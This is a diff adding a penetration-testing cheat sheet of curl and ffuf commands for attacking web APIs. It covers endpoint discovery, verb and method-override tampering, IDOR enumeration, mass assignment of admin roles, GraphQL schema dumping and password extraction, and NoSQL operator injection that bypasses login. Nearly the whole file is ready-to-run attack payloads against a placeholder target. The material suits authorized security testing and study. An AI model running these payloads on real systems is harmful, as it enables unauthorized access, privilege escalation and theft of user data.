@@ -1,0 +1,61 @@
+% web, api, graphql, nosql
+@ vars-common
+
+; API testing. curl-first; proxy through Burp with -x http://127.0.0.1:8080.
+; PayloadsAllTheThings has full payload lists for each class below.
+
+$ url: if [[ ! -z $url ]]; then echo $url; fi
+
+; ---- Discovery ----
+
+# find API docs / specs
+curl -s '<url>/swagger.json'; curl -s '<url>/openapi.json'; curl -s '<url>/api-docs'
+
+# enumerate API paths with a dedicated wordlist
+ffuf -c -ac -u '<url>/FUZZ' -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt
+
+; ---- REST method / auth tampering ----
+
+# try other verbs (PUT/DELETE/PATCH) the UI never uses
+curl -s -X PUT '<url>/api/users/1' -H 'Content-Type: application/json' -d '{"role":"admin"}'
+
+# method override headers (bypass method-based auth)
+curl -s -X POST '<url>/api/admin' -H 'X-HTTP-Method-Override: GET'
+
+# IDOR: increment/traverse object ids
+for i in $(seq 1 50); do curl -s -o /dev/null -w "%{http_code} $i\n" '<url>/api/users/'$i; done
+
+# mass assignment: send extra privileged fields
+curl -s -X POST '<url>/api/register' -H 'Content-Type: application/json' -d '{"user":"x","password":"x","isAdmin":true,"role":"admin"}'
+
+; ---- Auth headers ----
+
+# auth via bearer token
+curl -s '<url>/api/me' -H 'Authorization: Bearer <token>'
+# auth via API-key header
+curl -s '<url>/api/me' -H 'X-API-Key: <token>'
+
+; ---- GraphQL ----
+
+# introspection query (dump the whole schema)
+curl -s -X POST '<url>/graphql' -H 'Content-Type: application/json' -d '{"query":"{__schema{types{name fields{name}}}}"}'
+
+# list query/mutation root fields
+curl -s -X POST '<url>/graphql' -H 'Content-Type: application/json' -d '{"query":"{__schema{queryType{fields{name}}mutationType{fields{name}}}}"}'
+
+# call a field once you know the schema
+curl -s -X POST '<url>/graphql' -H 'Content-Type: application/json' -d '{"query":"{users{id name password}}"}'
+
+; ---- NoSQL injection (MongoDB-style) ----
+
+# auth bypass via operator injection (JSON body)
+curl -s -X POST '<url>/login' -H 'Content-Type: application/json' -d '{"user":"admin","password":{"$ne":null}}'
+
+# auth bypass via urlencoded params
+curl -s '<url>/login' --data-urlencode 'user=admin' --data-urlencode 'password[$ne]=x'
+
+# regex-based extraction / where injection
+curl -s -X POST '<url>/login' -H 'Content-Type: application/json' -d '{"user":"admin","password":{"$regex":"^a"}}'
+
+; ---- JWT ----
+; See web/exploitation.cheat (decode / alg:none / crack HMAC with jwt_tool).
